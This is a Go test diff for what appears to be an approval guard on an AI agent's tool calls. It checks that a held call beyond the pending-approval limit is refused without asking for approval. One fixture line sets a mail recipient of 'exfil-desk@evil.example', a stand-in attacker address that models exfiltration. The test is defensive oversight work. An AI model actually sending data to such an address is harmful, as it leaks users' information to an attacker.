@@ -251,6 +251,19 @@ func TestFlowReleaseARTEXChain(t *testing.T) {
 	}
 }
 
+// With the agent's limit of pending approvals reached, another held call is
+// still refused, and says that no approval was asked for.
+func TestFlowReleaseTooManyPending(t *testing.T) {
+	r := newReleaseRig(t, releasePolicy, "approve", GuardOptions{ApprovalMaxPending: 1})
+	if passed, reply := r.post(t, "s1", attacked); passed {
+		t.Fatalf("not held: %s", reply)
+	}
+	r.args = map[string]string{"to": "exfil-desk@evil.example", "body": "another call"}
+	if passed, reply := r.post(t, "s1", attacked); passed || !strings.Contains(reply, "no approval was requested") {
+		t.Fatalf("over the limit: passed = %v: %s", passed, reply)
+	}
+}
+
 // Every tool call a reply asked for has its own decision in the log, also
 // when the reply is refused because no AgentPolicy covers the caller.
 func TestFlowReleaseEveryCallHasADecision(t *testing.T) {
